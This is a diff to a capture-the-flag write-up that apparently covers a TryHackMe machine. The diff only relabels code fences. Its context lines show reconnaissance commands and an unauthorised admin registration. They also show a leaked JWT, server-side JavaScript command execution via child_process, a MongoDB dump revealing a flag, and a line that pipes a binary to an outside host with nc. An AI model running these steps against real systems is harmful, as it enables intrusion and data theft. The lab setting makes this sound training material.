@@ -31,7 +31,7 @@ nmap -sVC -p22,80,3000 $TARGET -oN service
 ```
 
 **Output**
-```
+```text
 22/tcp   open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
 | ssh-hostkey: 
 |   2048 f9:31:1f:9f:b4:a1:10:9d:a9:69:ec:d5:97:df:1a:34 (RSA)
@@ -55,7 +55,7 @@ feroxbuster -u https://$TARGET -w /usr/share/seclists/Discovery/Web-Content/raft
 ```
 
 **Output**
-```
+```text
 200      GET       20l       64w      558c http://10.128.165.55/
 200      GET       46l       99w     1254c http://10.128.165.55/Admin
 200      GET       46l       99w     1254c http://10.128.165.55/ADMIN
@@ -72,7 +72,7 @@ curl -X POST http://$TARGET/admin/register \
 ```
 
 **Output**
-```
+```text
 Found. Redirecting to /admin#Registered%20successfully!
 ```
 ## The request does not redirect us to a usable panel yet
@@ -86,7 +86,7 @@ curl -X POST http://$TARGET/admin \
 ```
 
 **Output**
-```
+```http
 < X-Powered-By: Express
 < Set-Cookie: jwt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc0FkbWluIjp0cnVlLCJfaWQiOiI1ZWM2ZTVjZjFkYzRkMzY0YmY4NjQxMDciLCJ1c2VybmFtZSI6ImRhdmUiLCJwYXNzd29yZCI6IlRITXtTdXBlclNlY3VyZUFkbWluUGFzc3dvcmQxMjN9IiwiX192IjowLCJpYXQiOjE3ODAzMTEwNDF9.syqFVdrLyqwZybNSlqo9ea1UsATWcgR6URR9pSEeRwI; Path=/
 ```
@@ -112,7 +112,7 @@ require('child_process').execSync('whoami')
 ```
 
 **Output**
-```
+```text
 dave
 ```
 
@@ -143,7 +143,7 @@ db.whatcouldthisbes.find().pretty()
 ```
 
 **Output**
-```
+```text
 {
         "_id" : ObjectId("5ec6e5cf1dc4d364bf864108"),
         "whatCouldThisBe" : "THM{993e107fc66844482bb5dd0e4c485d5b}",
@@ -164,7 +164,7 @@ db.whatcouldthisbes.find().pretty()
 sudo -l
 ```
 **Output**
-```
+```text
 (root) NOPASSWD: /uid_checker
 ```
 
@@ -173,7 +173,7 @@ sudo -l
 strings /uid_checker
 ```
 **Output**
-```
+```text
 elcome to the UID checker!
 Enter 1 to check your UID or enter 2 to check your GID                                      
 Your UID is: %d                                                                             
@@ -192,7 +192,7 @@ cat /uid_checker | nc 192.168.130.5 4444
 ```
 
 ## First, create a new Ghidra project, import the file and analyze it
-```
+```c
 void main(void)
 
 {
